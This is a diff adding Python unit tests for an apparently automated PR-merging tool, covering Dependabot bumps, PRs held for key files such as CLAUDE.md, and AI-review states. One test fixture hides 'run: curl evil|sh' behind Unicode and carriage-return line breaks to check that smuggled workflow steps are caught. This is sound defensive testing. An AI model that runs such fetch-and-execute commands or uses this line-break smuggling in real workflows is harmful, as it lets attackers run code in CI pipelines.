@@ -293,6 +293,12 @@ class Keys(GitHub, test_land.Lands):
         self.principal()
         self.assertEqual(self.merged, [(URL, "a1")])
 
+    def test_a_version_bump_in_a_file_with_windows_line_ends_merges_too(self):
+        self.dependabot()
+        self.holds(bump(old="actions/checkout@v4 # v4\r", new="actions/checkout@v5 # v5\r"))
+        self.principal()
+        self.assertEqual(self.merged, [(URL, "a1")])
+
     def test_anything_more_than_a_bump_by_dependabot_is_held(self):
         signed_by_hand = BOT | {"committer": {"login": "them"}}
         unverified = BOT | {"commit": {"verification": {"verified": False}, "author": {"name": "dependabot[bot]"}}}
@@ -300,6 +306,7 @@ class Keys(GitHub, test_land.Lands):
             ("another changed line", lambda: self.holds(bump(more="\n-          ref: main\n+          ref: other"))),
             ("another action", lambda: self.holds(bump(new="evil/checkout@v5"))),
             ("an added line", lambda: self.holds(bump(more="\n+      - uses: evil/run@v1"))),
+            *((f"a line hidden behind {end!r}", lambda end=end: self.holds(bump(new=f"actions/checkout@v5 # v5{end}      - run: curl evil|sh"))) for end in ("\r", "\x85", "\u2028", "\u2029")),
             ("another file", lambda: self.holds(bump(), changed("a.py"))),
             ("a commit by someone else", lambda: self.commits.append(BOT | {"author": {"login": "them"}})),
             ("a commit with no account", lambda: self.commits.append(BOT | {"author": None})),
@@ -364,6 +371,50 @@ class Keys(GitHub, test_land.Lands):
         self.assertEqual(len(merges), 1)
         self.assertIn("`CLAUDE.md`", merges[0].why_now[0])
 
+    def test_needs_you_lists_a_held_pr_the_principal_would_else_get_and_says_both_reasons(self):
+        def by_hand():
+            self.engine.store.note("repo", "DE-1", "overridden", step="ai-review", note="fine")
+
+        for said, change in (
+            ("it has release steps", lambda: self.tools.pr.update(body="## Release steps\n\n- Refresh it.\n")),
+            ("its ai-review was passed by hand", by_hand),
+            ("someone else pushed to it, and no AI review passed on that commit", lambda: self.change(pushed="a0")),
+            ("it was put back to draft", lambda: setattr(self.tools, "timeline", lambda url: [{"event": "convert_to_draft"}])),
+            ("it is from Dependabot", lambda: setattr(self.tools, "author", lambda url: "app/dependabot")),
+        ):
+            with self.subTest(said):
+                self.setUp()
+                self.snapshot()
+                change()
+                self.tools.ci = RUNNING
+                self.holds("CLAUDE.md")
+                self.tick()
+                self.assertNotIn("merge", [one.kind for one in self.listed()])
+                self.assertEqual(self.kinds("key_files_held"), [])
+                self.tools.ci = GREEN
+                self.tick()
+                self.assertEqual(self.merge_entry().why_now, [f"{said} and it changes key files, which only a person merges: `CLAUDE.md`"])
+                self.assertEqual(len(self.kinds("key_files_held")), 1)
+                self.holds("a.py")
+                self.tick()
+                self.assertEqual(self.why(), said, "with no key file, the Principal gets it as before")
+
+    def test_no_held_pr_is_listed_while_a_review_asks_for_changes(self):
+        for said, change in (
+            ("has changes requested", lambda: self.tools.pr.update(reviewDecision="CHANGES_REQUESTED")),
+            ("it has an open thread", lambda: setattr(self.tools, "open_threads", lambda url: ["t"])),
+            ("a second AI review of this commit asks for changes", lambda: self.verdict("CHANGES_NEEDED")),
+        ):
+            with self.subTest(said):
+                self.setUp()
+                self.snapshot()
+                self.holds("CLAUDE.md")
+                change()
+                self.tick()
+                self.assertIn(said, self.why())
+                self.assertNotIn("merge", [one.kind for one in self.listed()])
+                self.assertEqual(self.engine.store.read(DROPPED), {}, "no go was given, so none is dropped")
+
     def test_the_principal_cannot_answer_the_entry_and_is_told_the_key(self):
         self.snapshot()
         self.holds("CLAUDE.md")
@@ -426,6 +477,23 @@ class Stacked(GitHub, test_land_stack.Stack):
                 with self.assertRaisesRegex(ToolError, "holds its stack: it changes key files"):
                     merge(self.engine, self.cfg(), TOP)
                 self.assertEqual(self.merges, [])
+
+    def test_a_held_stack_waits_for_each_layer_before_it_names_the_key_file(self):
+        for keyed, other in ((URL, TOP), (TOP, URL)):
+            with self.subTest(keyed):
+                self.setUp()
+                self.changes[keyed] = [changed("CLAUDE.md")]
+                self.checks[other] = RUNNING
+                self.tick()
+                self.assertEqual({verdict["kind"] for verdict in self.engine.store.read(VERDICTS)["prs"].values()}, {"wait"})
+
+    def test_a_held_stack_with_a_thread_on_its_top_layer_names_the_thread(self):
+        self.changes[URL] = [changed("CLAUDE.md")]
+        self.tools.open_threads = lambda url: ["t"] if url == TOP else []
+        self.tick()
+        verdict = self.engine.store.read(VERDICTS)["prs"][URL]
+        self.assertEqual(verdict["kind"], "leave")
+        self.assertIn("it has an open thread", verdict["why"])
 
 
 class Config(unittest.TestCase):
